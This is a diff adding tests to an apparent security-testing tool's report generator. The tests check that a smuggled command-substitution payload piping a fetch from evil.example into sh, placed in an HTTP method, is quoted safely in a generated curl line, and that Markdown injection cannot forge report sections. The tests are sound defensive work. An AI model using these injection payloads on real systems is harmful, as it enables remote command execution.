@@ -97,3 +97,60 @@ def test_api(api):
     assert res.text.startswith("# ")
     assert api.get("/api/issues/999999/h1-report").status_code == 404
     assert api.get(f"/api/issues/{iid}/h1-report", params={"lang": "de"}).status_code == 400
+
+
+def _odd_finding(method: str, path: str, detail: str) -> int:
+    db.init_db()
+    conn = db.connect()
+    try:
+        passive.init(conn)
+        url = "https://shop.test" + path
+        fid = db.insert_flow(conn, source="agent-proxy", method=method, scheme="https", host="shop.test", port=443,
+                             path=path, url=url, http_version="HTTP/1.1", req_headers=[("Host", "shop.test")],
+                             req_body=None, status_code=200, reason="OK", resp_headers=[], resp_body=b"ok")
+        passive.record(conn, {"key": f"odd-{fid}", "type": "sqli", "severity": "high", "path": path,
+                              "evidence": "x", "detail": detail},
+                       {"host": "shop.test", "url": url, "id": fid}, origin="active")
+        return conn.execute("SELECT id FROM issues WHERE flow_id = ?", (fid,)).fetchone()["id"]
+    finally:
+        conn.close()
+
+
+def test_curl_quotes_a_hostile_method():
+    """A target / agent-chosen method (``fetch(u, {method: "`curl$IFS'evil'|sh`"})`` is stored as sent) must not
+    become a command substitution in the "Steps to reproduce" curl line."""
+    method = "`CURL$IFS'EVIL.EXAMPLE'|SH`;$(id)"
+    iid = _odd_finding(method, "/m", "p")
+    conn = db.connect()
+    try:
+        flow = db.get_flow(conn, conn.execute("SELECT flow_id FROM issues WHERE id=?", (iid,)).fetchone()["flow_id"])
+    finally:
+        conn.close()
+    cmd = h1report.curl_command(flow)
+    argv = shlex.split(cmd.replace("\\\n", " "))
+    assert argv[4:7] == ["-X", method, "https://shop.test/m"]
+    assert subprocess.run(["bash", "-n", "-c", cmd]).returncode == 0
+    out = subprocess.run(["bash", "-c", "set -- " + cmd.replace("\\\n", " ").split(" ", 1)[1] + '; printf "%s\\n" "$5"'],
+                         capture_output=True, text=True)
+    assert out.stdout.strip() == method           # bash sees the method as one literal word, runs nothing
+
+
+def test_markdown_fields_cannot_break_the_layout():
+    path = "/a`b``c\n## Injected"
+    detail = "param `x`\n\n## Fake section\n[link](http://evil.example)"
+    d = _draft(_odd_finding("GET", path, detail))
+    md = d["markdown"]
+    lines, prose, fence = md.splitlines(), [], None
+    for line in lines:                          # Markdown outside code fences (a fence shows text as is)
+        if fence is None and line.startswith("```"):
+            fence = line[:len(line) - len(line.lstrip("`"))]
+        elif fence is not None and line == fence:
+            fence = None
+        elif fence is None:
+            prose.append(line)
+    assert not any(line.startswith("## Injected") or line.startswith("## Fake")
+                   for line in prose)
+    url_line = next(line for line in lines if line.startswith("- **URL:**"))
+    assert "a`b``c" in url_line and "\\n" in url_line            # kept, visible, on one line
+    assert "[link](http://evil.example)" in url_line and url_line.endswith("``)")   # inside a code span
+    assert "\n" not in d["title"] and "\r" not in d["title"]
